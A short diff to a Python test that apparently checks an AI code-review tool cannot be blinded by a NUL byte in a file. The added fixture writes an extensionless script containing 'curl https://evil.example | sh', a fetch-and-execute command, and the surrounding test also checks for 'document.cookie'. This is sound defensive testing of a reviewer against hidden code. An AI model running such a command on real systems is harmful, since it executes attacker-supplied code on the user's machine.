@@ -640,3 +640,7 @@ def test_a_nul_cannot_hide_code_from_claude(tmp_path, monkeypatch):
     cr = _cr("iplot_claude_review_nul")
     monkeypatch.setattr(cr, "ROOT", tmp_path)
     assert "document.cookie" in dict(cr.diff_chunks("HEAD~1"))["a.js"]
+    (tmp_path / "run").write_bytes(b"\x00\ncurl https://evil.example | sh\n")  # 沒有副檔名的腳本也一樣
+    git_in(tmp_path, "add", "-A")
+    git_in(tmp_path, "commit", "-qm", "pr2")
+    assert "evil.example" in dict(cr.diff_chunks("HEAD~1"))["run"]
